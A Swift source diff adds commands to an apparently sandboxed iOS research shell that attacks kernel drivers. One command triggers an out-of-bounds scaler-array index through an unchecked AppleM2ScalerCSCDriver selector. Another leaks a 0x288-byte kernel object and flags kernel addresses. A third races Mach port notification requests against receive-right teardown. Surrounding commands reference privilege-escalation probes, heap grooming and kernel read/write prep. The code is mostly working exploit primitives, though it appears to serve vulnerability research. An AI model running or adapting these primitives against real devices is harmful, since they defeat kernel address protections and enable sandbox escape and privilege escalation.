@@ -489,6 +489,11 @@ final class BuiltinShell: ShellLike {
           uid0              honest setuid(0) probe + what root requires
           tryroot           off-book privesc probes (syscalls, mach, paths)
           uname [-a]        kernel identification
+          jit [exec]        JSC image identity (LC_UUID against the 24A446 pin)
+                            plus this process's executable-memory rights
+                            (jsc27 lane: jsc27/README.md). `exec` adds the
+                            execution test, which KILLS this process when the
+                            platform refuses — omit it in a shared shell.
           pwd | cd DIR      working directory
           ls [-l] [DIR]     directory listing
           cat FILE...       print files (sandbox-readable only)
@@ -514,6 +519,8 @@ final class BuiltinShell: ShellLike {
                             reachability + sel[6] readback for
                             AppleDiskImageDevice / DIDeviceIOUserClient
                             (F1 info-leak candidate, outStruct=0xc58)
+          ipcrace [ITERS] [sp|dead|mix] [SENDERS]
+                            port-request-table race stimulus (sends vs request teardown)
           dirace [IT] [RD] [COUNT] disk-image UC sel[6] 3160-byte output
                             readback; prints non-zero byte count + first
                             non-zero offset as leak indicator
@@ -852,6 +859,7 @@ final class BuiltinShell: ShellLike {
         case "rtgw": out = cmdRtGw(args: Array(parts.dropFirst()))
         case "krwprep": out = cmdKRWPrep(args: Array(parts.dropFirst()))
         case "whoami": out = pwName(getuid()) + "\n"
+        case "jit": out = JitProbe.run(includeExecution: parts.dropFirst().contains("exec")) + "\n"
         case "xpcprobe": out = cmdXpcProbe(args: Array(parts.dropFirst()))
         case "lzleak": out = cmdLzLeak(args: Array(parts.dropFirst()))
         case "lzgroom": out = cmdLzGroom(args: Array(parts.dropFirst()))
@@ -880,6 +888,7 @@ final class BuiltinShell: ShellLike {
         case "probe": out = cmdProbe(args: Array(parts.dropFirst()))
         case "surfoext": out = cmdProbe(args: ["-surfoext"])
         case "dirace": out = cmdDIRace(args: Array(parts.dropFirst()))
+        case "ipcrace": out = cmdIpcRace(args: Array(parts.dropFirst()))
         case "race": out = cmdRace(args: Array(parts.dropFirst()))
         case "ave": out = cmdAVE(args: Array(parts.dropFirst()))
         case "jpeg": out = cmdJPEG(args: Array(parts.dropFirst()))
@@ -913,6 +922,8 @@ final class BuiltinShell: ShellLike {
         case "fdleak": out = cmdFdLeak(args: Array(parts.dropFirst()))
         case "xpcsend": out = cmdXPCSend(args: Array(parts.dropFirst()))
         case "sbxread": out = cmdSandboxRead(args: Array(parts.dropFirst()))
+        case "sbmcm": out = SandboxMCM.run(args: Array(parts.dropFirst()))
+        case "sbmlist": out = SandboxPaths.run(args: Array(parts.dropFirst()))
         case "decmpfs": out = cmdDecmpfs(args: Array(parts.dropFirst()))
         case "appendfile": out = cmdAppendFile(args: Array(parts.dropFirst()))
         case "cmop": out = cmdCMOp(args: Array(parts.dropFirst()))
@@ -969,6 +980,8 @@ final class BuiltinShell: ShellLike {
         case "scalerfuzz": out = cmdScalerFuzz(args: Array(parts.dropFirst()))
         case "scalerprops": out = cmdScalerProps(args: Array(parts.dropFirst()))
         case "scalertear": out = cmdScalerTear(args: Array(parts.dropFirst()))
+        case "scalerleak": out = cmdScalerLeak(args: Array(parts.dropFirst()))
+        case "scalermode": out = cmdScalerMode(args: Array(parts.dropFirst()))
         case "imffuzz": out = cmdIMFFuzz(args: Array(parts.dropFirst()))
         case "imfbringup": out = cmdIMFBringup(args: Array(parts.dropFirst()))
         case "imfrace": out = cmdIMFRace(args: Array(parts.dropFirst()))
@@ -5721,6 +5734,365 @@ final class BuiltinShell: ShellLike {
         ]
         return ioExactMethodProbe(service: "AppleM2ScalerCSCDriver", label: "scalerfuzz",
                                   probes: probes)
+    }
+
+    /// scalermode — submit a real surface copy with a chosen selector-10 mode.
+    ///
+    /// Selector 10 stores the caller's u32 into client+0x158 without a range
+    /// check. Selector 1 copies that value to op+0xc94, where the ring builder
+    /// uses it as an index into the scaler array at [client+0x40 + mode*8].
+    /// Modes 0-3 are the intended range; mode >= 4 reads past the array.
+    /// This probe creates a 64x64 BGRA source/destination pair, submits an
+    /// async copy, and polls the destination surface so op completion is
+    /// observable even though the submit call only reports acceptance.
+    private func cmdScalerMode(args: [String]) -> String {
+        let modeArg = (args.first ?? "0").lowercased()
+        let mode: UInt32 = modeArg.hasPrefix("0x")
+            ? (UInt32(modeArg.dropFirst(2), radix: 16) ?? 0)
+            : (UInt32(modeArg) ?? 0)
+        let asyncSubmit = !args.contains("sync")
+        let skipSubmit = args.contains("nosubmit")
+        let pollMs = args.dropFirst().compactMap { Int($0) }.first ?? 400
+        // Optional key=value overrides so the probe can drive planar formats and
+        // real scaling, which are the configurations that engage the scaler
+        // pipeline instead of a same-size packed blit.
+        var fmt: UInt32 = 0x42475241   // 'BGRA'
+        var srcW = 64, srcH = 64, dstW = 64, dstH = 64
+        for a in args {
+            let kv = a.split(separator: "=", maxSplits: 1).map(String.init)
+            guard kv.count == 2 else { continue }
+            let v = kv[1].lowercased()
+            switch kv[0].lowercased() {
+            case "fmt":
+                if v.count == 4 {
+                    fmt = v.utf8.reduce(0) { ($0 << 8) | UInt32($1) }
+                } else if v.hasPrefix("0x"), let n = UInt32(v.dropFirst(2), radix: 16) {
+                    fmt = n
+                }
+            case "sw": srcW = Int(v) ?? srcW
+            case "sh": srcH = Int(v) ?? srcH
+            case "dw": dstW = Int(v) ?? dstW
+            case "dh": dstH = Int(v) ?? dstH
+            default: break
+            }
+        }
+        let srcBytes = max(0x4000, srcW * srcH * 4)
+        let dstBytes = max(0x4000, dstW * dstH * 4)
+        var lines = ["scalermode — sel10 mode=\(mode) fmt=0x\(String(fmt, radix: 16)) \(srcW)x\(srcH)->\(dstW)x\(dstH) submit=\(skipSubmit ? "none" : (asyncSubmit ? "async" : "sync"))"]
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return lines.joined(separator: "\n") + "\n  dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return lines.joined(separator: "\n") + "\n  dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let call = unsafeBitCast(fCM, to: CMFn.self)
+
+        // Planar 4:2:0 formats carry one byte per element; packed formats four.
+        let planar = fmt == 0x34323066 || fmt == 0x34323076
+            || fmt == 0x4e563132 || fmt == 0x34323069
+        let bpe = planar ? 1 : 4
+
+        func makeSurface(_ w: Int, _ h: Int) -> IOSurfaceRef? {
+            let p: [AnyHashable: Any] = [
+                kIOSurfaceWidth: w, kIOSurfaceHeight: h,
+                kIOSurfaceBytesPerElement: bpe, kIOSurfacePixelFormat: fmt,
+            ]
+            return IOSurfaceCreate(p as CFDictionary)
+        }
+        guard let src = makeSurface(srcW, srcH),
+              let dst = makeSurface(dstW, dstH) else {
+            return lines.joined(separator: "\n") + "\n  IOSurfaceCreate failed\n"
+        }
+        let srcID = IOSurfaceGetID(src)
+        let dstID = IOSurfaceGetID(dst)
+        lines.append(String(format: "  surfaces src=%u dst=%u alloc=%d/%d",
+                            srcID, dstID,
+                            IOSurfaceGetAllocSize(src), IOSurfaceGetAllocSize(dst)))
+
+        func fill(_ surface: IOSurfaceRef, _ value: UInt8) {
+            var s: UInt32 = 0
+            _ = IOSurfaceLock(surface, [], &s)
+            let base = IOSurfaceGetBaseAddress(surface)
+            memset(base, Int32(value), IOSurfaceGetAllocSize(surface))
+            _ = IOSurfaceUnlock(surface, [], &s)
+        }
+        func counts(_ surface: IOSurfaceRef) -> (Int, Int) {
+            var s: UInt32 = 0
+            _ = IOSurfaceLock(surface, [], &s)
+            var a = 0
+            var b = 0
+            let n = min(IOSurfaceGetAllocSize(surface), dstBytes)
+            let p = IOSurfaceGetBaseAddress(surface).assumingMemoryBound(to: UInt8.self)
+            for i in 0..<n {
+                if p[i] == 0x41 { a += 1 }
+                if p[i] == 0xcc { b += 1 }
+            }
+            _ = IOSurfaceUnlock(surface, [], &s)
+            return (a, b)
+        }
+        fill(src, 0x41)
+        fill(dst, 0xcc)
+        let pre = counts(dst)
+        lines.append("  pre-submit dst src-bytes=\(pre.0) canary=\(pre.1)")
+
+        guard let dict = ioMatch("AppleM2ScalerCSCDriver") else {
+            return lines.joined(separator: "\n") + "\n  IOServiceMatching failed\n"
+        }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return lines.joined(separator: "\n") + "\n  service not present\n" }
+        var conn: UInt32 = 0
+        var opened = false
+        for t: UInt32 in 0...3 {
+            conn = 0
+            if ioOpen(svc, task, t, &conn) == 0 && conn != 0 { opened = true; break }
+        }
+        if !opened { return lines.joined(separator: "\n") + "\n  cannot open\n" }
+
+        // The completion ring builder is the only consumer of the mode-indexed
+        // array. Attach a notification port so the async completion path has a
+        // client to signal; if that path runs, a wild mode faults immediately.
+        var notifyPort: mach_port_t = 0
+        if args.contains("notify"), let fSetNP = dlsym(kit, "IOConnectSetNotificationPort") {
+            let setNP = unsafeBitCast(fSetNP, to:
+                (@convention(c) (UInt32, UInt32, UInt32, UInt) -> Int32).self)
+            if mach_port_allocate(mach_task_self_, MACH_PORT_RIGHT_RECEIVE, &notifyPort) == KERN_SUCCESS {
+                let nkr = setNP(conn, 0, notifyPort, 0)
+                lines.append(String(format: "  notify port=%u set=0x%08x", notifyPort, UInt32(bitPattern: nkr)))
+            }
+        }
+
+        var modeBuf = [UInt8](repeating: 0, count: 0x18)
+        withUnsafeBytes(of: mode) { modeBuf.replaceSubrange(0..<4, with: $0) }
+        var outCnt: UInt32 = 0
+        var stOutCnt = 0
+        let modeKR = modeBuf.withUnsafeBytes { mb -> Int32 in
+            call(conn, 10, nil, 0, mb.baseAddress, 0x18, nil, &outCnt, nil, &stOutCnt)
+        }
+        lines.append(String(format: "  sel10 kr=0x%08x", UInt32(bitPattern: modeKR)))
+        if modeKR != 0 { _ = ioClose(conn); return lines.joined(separator: "\n") + "\n" }
+
+        if !skipSubmit {
+            var sub = [UInt8](repeating: 0, count: 0x1b0)
+            withUnsafeBytes(of: srcID) { sub.replaceSubrange(0..<4, with: $0) }
+            withUnsafeBytes(of: dstID) { sub.replaceSubrange(4..<8, with: $0) }
+            var flag: UInt64 = asyncSubmit ? 1 : 0
+            withUnsafeBytes(of: &flag) { sub.replaceSubrange(8..<16, with: $0) }
+            var sOut = [UInt64](repeating: 0, count: 1)
+            var sOutCnt: UInt32 = 0
+            stOutCnt = 0
+            let kr = sub.withUnsafeBytes { sb -> Int32 in
+                call(conn, 1, nil, 0, sb.baseAddress, sub.count,
+                     &sOut, &sOutCnt, nil, &stOutCnt)
+            }
+            lines.append(String(format: "  sel1 kr=0x%08x", UInt32(bitPattern: kr)))
+        }
+
+        let deadline = Date().addingTimeInterval(Double(pollMs) / 1000.0)
+        var last = (-1, -1)
+        while Date() < deadline {
+            let c = counts(dst)
+            if c != last { lines.append("  poll src-bytes=\(c.0) canary=\(c.1)"); last = c }
+            if c.0 > 0 { break }
+            usleep(10000)
+        }
+        let final = counts(dst)
+        lines.append("  final src-bytes=\(final.0) canary=\(final.1)/\(min(IOSurfaceGetAllocSize(dst), dstBytes))")
+        usleep(200000)
+        _ = ioClose(conn)
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// scalerleak — AppleM2ScalerCSCDriver selector 11.
+    ///
+    /// The legacy 0x30-stride table at 0xfffffff007f0dea0 declares selector 11
+    /// as structOut=0x288 with no struct input. The handler at
+    /// 0xfffffff008db0560 checks that *outputStructCnt == 0x288 and then copies
+    /// 0x288 bytes from the provider's first-set slot descriptor
+    /// ([provider->slot[i] + 0xb0]) straight into the caller's output buffer.
+    /// That source is kernel memory, so a successful call returns a kernel
+    /// object image to the sandboxed app.
+    private func cmdScalerLeak(args: [String]) -> String {
+        let live = args.contains("live")
+        let asyncSubmit = args.contains("async")
+        var lines = ["scalerleak — AppleM2ScalerCSCDriver sel 11 structOut=0x288 (kernel object read)"
+                     + (live ? " [live submit\(asyncSubmit ? " async" : " sync")]" : "")]
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return lines.joined(separator: "\n") + "\n  dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return lines.joined(separator: "\n") + "\n  dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let call = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch("AppleM2ScalerCSCDriver") else {
+            return lines.joined(separator: "\n") + "\n  IOServiceMatching failed\n"
+        }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return lines.joined(separator: "\n") + "\n  service not present\n" }
+        var conn: UInt32 = 0
+        var opened = false
+        var usedType: UInt32 = 0
+        for t: UInt32 in 0...3 {
+            conn = 0
+            if ioOpen(svc, task, t, &conn) == 0 && conn != 0 {
+                usedType = t; opened = true; break
+            }
+        }
+        if !opened { return lines.joined(separator: "\n") + "\n  cannot open\n" }
+        defer { _ = ioClose(conn) }
+        lines.append("  open type \(usedType)")
+
+        func dump(_ tag: String, _ buf: [UInt8], _ kr: Int32) {
+            lines.append(String(format: "  %@ kr=0x%08x bytes=%d",
+                                tag, UInt32(bitPattern: kr), buf.count))
+            var i = 0
+            while i < buf.count {
+                let n = min(16, buf.count - i)
+                let hex = (0..<n).map { String(format: "%02x", buf[i + $0]) }
+                    .joined(separator: " ")
+                lines.append(String(format: "    %04x  %@", i, hex))
+                i += 16
+            }
+            var q = 0
+            while q + 8 <= buf.count {
+                var v: UInt64 = 0
+                for b in 0..<8 { v |= UInt64(buf[q + b]) << (8 * UInt64(b)) }
+                if v != 0 {
+                    let note = (v >> 48) == 0xffff ? "  <- kernel VA" : ""
+                    lines.append(String(format: "    +%03x  %016llx%@", q, v, note))
+                }
+                q += 8
+            }
+        }
+
+        // Does the selector-10 mode index the selector-11 leak source? If the
+        // 0x288-byte image changes with the mode, the fixed disclosure becomes
+        // a mode-indexed kernel read.
+        if args.contains("sweep") {
+            for m: UInt32 in [0, 1, 2, 3, 4, 5, 6, 7, 0x100] {
+                var mb = [UInt8](repeating: 0, count: 0x18)
+                withUnsafeBytes(of: m) { mb.replaceSubrange(0..<4, with: $0) }
+                var oc: UInt32 = 0
+                var sc = 0
+                let mkr = mb.withUnsafeBytes { p -> Int32 in
+                    call(conn, 10, nil, 0, p.baseAddress, 0x18, nil, &oc, nil, &sc)
+                }
+                var buf = [UInt8](repeating: 0, count: 0x288)
+                var sz = 0x288
+                var o2: UInt32 = 0
+                var s2 = 0
+                var zero: UInt64 = 0
+                let kr = withUnsafePointer(to: &zero) { sp in
+                    buf.withUnsafeMutableBytes { d -> Int32 in
+                        call(conn, 11, sp, 0, nil, 0, nil, &o2, d.baseAddress!, &sz)
+                    }
+                }
+                var sum: UInt64 = 0
+                for b in buf { sum = sum &* 31 &+ UInt64(b) }
+                let head = buf.prefix(16).map { String(format: "%02x", $0) }.joined()
+                lines.append(String(format: "  mode %-4u sel10=0x%08x sel11=0x%08x sum=%016llx head=%@",
+                                    m, UInt32(bitPattern: mkr), UInt32(bitPattern: kr), sum, head))
+            }
+            return lines.joined(separator: "\n") + "\n"
+        }
+
+        // Control: the old 0x298 probe size must be rejected before the handler.
+        do {
+            var buf = [UInt8](repeating: 0, count: 0x298)
+            var sz = 0x298
+            var outCnt: UInt32 = 0
+            var scalar: UInt64 = 0
+            let kr = withUnsafePointer(to: &scalar) { sp in
+                buf.withUnsafeMutableBytes { dst -> Int32 in
+                    call(conn, 11, sp, 0, nil, 0, nil, &outCnt, dst.baseAddress!, &sz)
+                }
+            }
+            lines.append(String(format: "  ctrl 0x298 -> 0x%08x (expect 0xe00002c2)",
+                                UInt32(bitPattern: kr)))
+        }
+
+        func leak(_ tag: String) {
+            var buf = [UInt8](repeating: 0, count: 0x288)
+            var sz = 0x288
+            var outCnt: UInt32 = 0
+            var scalar: UInt64 = 0
+            let kr = withUnsafePointer(to: &scalar) { sp in
+                buf.withUnsafeMutableBytes { dst -> Int32 in
+                    call(conn, 11, sp, 0, nil, 0, nil, &outCnt, dst.baseAddress!, &sz)
+                }
+            }
+            dump(tag, buf, kr)
+        }
+
+        leak("sel11 pass1")
+        if live {
+            // Bind a real 32x32 BGRA surface pair to the provider through the
+            // ordinary selector-1 sync path, then re-read the slot context.
+            let props: [AnyHashable: Any] = [
+                kIOSurfaceWidth: 32, kIOSurfaceHeight: 32,
+                kIOSurfaceBytesPerElement: 4, kIOSurfacePixelFormat: 0x42475241,
+            ]
+            if let src = IOSurfaceCreate(props as CFDictionary),
+               let dst = IOSurfaceCreate(props as CFDictionary) {
+                let srcID = IOSurfaceGetID(src)
+                let dstID = IOSurfaceGetID(dst)
+                lines.append(String(format: "  live surfaces src=%u dst=%u", srcID, dstID))
+                var sub = [UInt8](repeating: 0, count: 0x1b0)
+                withUnsafeBytes(of: srcID) { sub.replaceSubrange(0..<4, with: $0) }
+                withUnsafeBytes(of: dstID) { sub.replaceSubrange(4..<8, with: $0) }
+                var asyncFlag: UInt64 = asyncSubmit ? 1 : 0
+                withUnsafeBytes(of: &asyncFlag) { sub.replaceSubrange(8..<16, with: $0) }
+                var sOut = [UInt64](repeating: 0, count: 1)
+                var sOutCnt: UInt32 = 0
+                var stOutCnt = 0
+                let kr = sub.withUnsafeBytes { sb -> Int32 in
+                    call(conn, 1, nil, 0, sb.baseAddress, sub.count,
+                         &sOut, &sOutCnt, nil, &stOutCnt)
+                }
+                lines.append(String(format: "  sel1 sync kr=0x%08x", UInt32(bitPattern: kr)))
+            } else {
+                lines.append("  IOSurfaceCreate failed")
+            }
+            leak("sel11 after-sync")
+        }
+        leak("sel11 pass2")
+        return lines.joined(separator: "\n") + "\n"
     }
 
     /// Exercise the non-null IOSurfaceAccelerator property path used by the
@@ -10958,6 +11330,95 @@ final class BuiltinShell: ShellLike {
     //
     // Service may be absent without a mounted disk image. `dirace` without a
     // prior `probe -didevice` will report the absent-service case cleanly.
+
+    // ---------------------------------------------------------------- ipcrace
+    // Stimulus for the port-request-table free path (see
+    // results/ipc_request_table_write_localized_2026-11-28.md). Registers
+    // send-possible / dead-name notification requests on a fresh port, sends to
+    // it from helper threads, then destroys the receive right so the request
+    // free path runs concurrently with the send path.
+    private func ipcSendEmpty(_ port: mach_port_t) -> Bool {
+        var msg = mach_msg_header_t()
+        msg.msgh_bits = mach_msg_bits_t(UInt32(MACH_MSG_TYPE_COPY_SEND))
+        msg.msgh_size = mach_msg_size_t(MemoryLayout<mach_msg_header_t>.size)
+        msg.msgh_remote_port = port
+        msg.msgh_local_port = 0
+        msg.msgh_id = 0
+        return mach_msg(&msg, MACH_SEND_MSG, msg.msgh_size, 0, 0, 0, 0) == KERN_SUCCESS
+    }
+
+    private func cmdIpcRace(args: [String]) -> String {
+        // ipcrace [ITERS] [MODE: sp|dead|mix] [SENDERS]
+        let iters    = max(1, min(1_000_000, args.first.flatMap { Int($0) } ?? 20000))
+        let mode     = args.count > 1 ? args[1] : "mix"
+        let nsenders = max(1, min(4, args.count > 2 ? (Int(args[2]) ?? 1) : 1))
+        let task = mach_task_self_
+
+        var notify: mach_port_t = 0
+        guard mach_port_allocate(task, MACH_PORT_RIGHT_RECEIVE, &notify) == KERN_SUCCESS else {
+            return "ipcrace: notify port alloc failed\n"
+        }
+        _ = mach_port_insert_right(task, notify, notify, mach_msg_type_name_t(MACH_MSG_TYPE_MAKE_SEND))
+        let NOTIFY_NO_SENDERS: mach_msg_id_t    = 67
+        let NOTIFY_DEAD_NAME: mach_msg_id_t     = 69
+        let NOTIFY_SEND_POSSIBLE: mach_msg_id_t = 70
+
+        var created = 0, reqs = 0, sent = 0, destroyed = 0, errs = 0, done = 0
+        var sharedPort: mach_port_t = 0
+        var stopFlag = false
+        let lock = NSLock()
+        let t0 = Date()
+
+        var senders: [Thread] = []
+        for _ in 0..<nsenders {
+            let th = Thread {
+                while true {
+                    lock.lock(); let p = sharedPort; let s = stopFlag; lock.unlock()
+                    if s { break }
+                    if p != 0 { _ = self.ipcSendEmpty(p) }
+                }
+            }
+            th.stackSize = 512 * 1024
+            th.start()
+            senders.append(th)
+        }
+
+        for _ in 0..<iters {
+            done += 1
+            var p: mach_port_t = 0
+            guard mach_port_allocate(task, MACH_PORT_RIGHT_RECEIVE, &p) == KERN_SUCCESS else { errs += 1; continue }
+            created += 1
+            _ = mach_port_insert_right(task, p, p, mach_msg_type_name_t(MACH_MSG_TYPE_MAKE_SEND))
+            lock.lock(); sharedPort = p; lock.unlock()
+
+            var prev: mach_port_t = 0
+            if mode != "dead" {
+                _ = mach_port_request_notification(task, p, NOTIFY_SEND_POSSIBLE, 0, notify,
+                                                   mach_msg_type_name_t(MACH_MSG_TYPE_MAKE_SEND_ONCE), &prev)
+                reqs += 1
+            }
+            if mode != "sp" {
+                _ = mach_port_request_notification(task, p, NOTIFY_DEAD_NAME, 0, notify,
+                                                   mach_msg_type_name_t(MACH_MSG_TYPE_MAKE_SEND_ONCE), &prev)
+                reqs += 1
+                _ = mach_port_request_notification(task, p, NOTIFY_NO_SENDERS, 0, notify,
+                                                   mach_msg_type_name_t(MACH_MSG_TYPE_MAKE_SEND_ONCE), &prev)
+                reqs += 1
+            }
+
+            for _ in 0..<2 where self.ipcSendEmpty(p) { sent += 1 }
+
+            if mach_port_destroy(task, p) == KERN_SUCCESS { destroyed += 1 }
+            lock.lock(); sharedPort = 0; lock.unlock()
+        }
+        lock.lock(); stopFlag = true; lock.unlock()
+        for th in senders { _ = th }
+
+        let dt = Date().timeIntervalSince(t0)
+        return String(format: "ipcrace %@: iters=%d created=%d requests=%d sent=%d destroyed=%d errs=%d wall=%.2fs rate=%.0f/s\n",
+                      mode, done, created, reqs, sent, destroyed, errs, dt, Double(done) / max(dt, 0.001))
+    }
+
     private func cmdDIRace(args: [String]) -> String {
         let iters   = args.first.flatMap            { Int($0) } ?? 8
         let rounds  = args.dropFirst().first.flatMap { Int($0) } ?? 2
